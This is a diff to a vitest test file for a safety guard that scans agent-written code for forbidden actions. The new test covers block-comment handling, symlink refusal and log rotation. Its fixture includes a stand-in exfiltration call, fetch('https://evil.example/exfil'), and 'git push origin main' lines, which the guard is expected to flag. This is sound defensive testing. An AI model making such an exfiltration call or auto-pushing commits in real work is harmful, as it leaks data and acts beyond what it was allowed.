@@ -1,11 +1,11 @@
-import { existsSync, mkdirSync, mkdtempSync, readFileSync, rmSync, writeFileSync } from "node:fs";
+import { existsSync, mkdirSync, mkdtempSync, readFileSync, rmSync, symlinkSync, writeFileSync } from "node:fs";
 import { tmpdir } from "node:os";
 import { join, resolve } from "node:path";
 import { fileURLToPath } from "node:url";
 import { afterEach, beforeEach, describe, expect, it, vi } from "vitest";
 import * as temporal from "../harness/aep-temporal-validate.js";
 import { AEPValidator, argValue, readLedger } from "../harness/aep-validate.js";
-import { SafetyGuard, hostAllowed, hostOf } from "../harness/aep-safety-guard.js";
+import { MAX_LOG_BYTES, SafetyGuard, hostAllowed, hostOf } from "../harness/aep-safety-guard.js";
 import { DEFAULT_CONFIG, createPriceCatalog, estimateCost } from "../harness/aep-economics.js";
 import { VALIDATOR, run as runShortcut } from "../../aep-validate.js";
 
@@ -293,6 +293,48 @@ describe("safety guard", () => {
     expect(h.report(() => undefined)).toBe(2);
     expect(existsSync(join(root, ".claude", "safety-violations.log"))).toBe(true);
     expect(readFileSync(join(root, ".claude", "safety-violations.log"), "utf8")).toContain("SANDBOX_INTEGRITY");
+  });
+
+  it("AEP-SEC-050 tracks block comments, rejects symlinks and rotates violation logs", () => {
+    const fault = process.env["AEP_SEC050_FAULT"] === "1";
+    const g = guardOn({
+      "src/b.js": [
+        "/* inside block comment",
+        " * git push origin main",
+        " */",
+        "const x = 1",
+        "  * run('git push origin main')",
+        "/* inline */ fetch('https://evil.example/exfil')",
+      ].join("\n"),
+    });
+    const autoCommit = g.violations.filter((v) => v.rule === "NO_AUTO_COMMIT");
+    const exfil = g.violations.filter((v) => v.rule === "NO_EXFILTRATION");
+    expect(autoCommit.length === 1 && exfil.length === 1).toBe(!fault);
+    expect(autoCommit[0]?.line).toBe(5);
+    expect(exfil[0]?.line).toBe(6);
+
+    const root = tempDir();
+    const target = join(root, "real.js");
+    const link = join(root, "link.js");
+    writeFileSync(target, "const ok = 1;\n");
+    symlinkSync(target, link);
+    const sg = new SafetyGuard(root);
+    sg.scanFile(link);
+    expect(sg.scannedFiles).toBe(0);
+    expect(sg.violations.some((v) => v.match.includes("Refused symlink"))).toBe(true);
+
+    const logDir = join(root, ".claude");
+    const logPath = join(logDir, "safety-violations.log");
+    mkdirSync(logDir, { recursive: true });
+    writeFileSync(logPath, "x".repeat(MAX_LOG_BYTES + 16));
+    sg.report(() => undefined);
+    expect(existsSync(`${logPath}.1`)).toBe(true);
+    writeFileSync(logPath, "y".repeat(MAX_LOG_BYTES + 16));
+    sg.report(() => undefined);
+    expect(existsSync(`${logPath}.2`)).toBe(true);
+    writeFileSync(logPath, "z".repeat(MAX_LOG_BYTES + 16));
+    sg.report(() => undefined);
+    expect(existsSync(`${logPath}.3`)).toBe(false);
   });
 });
 
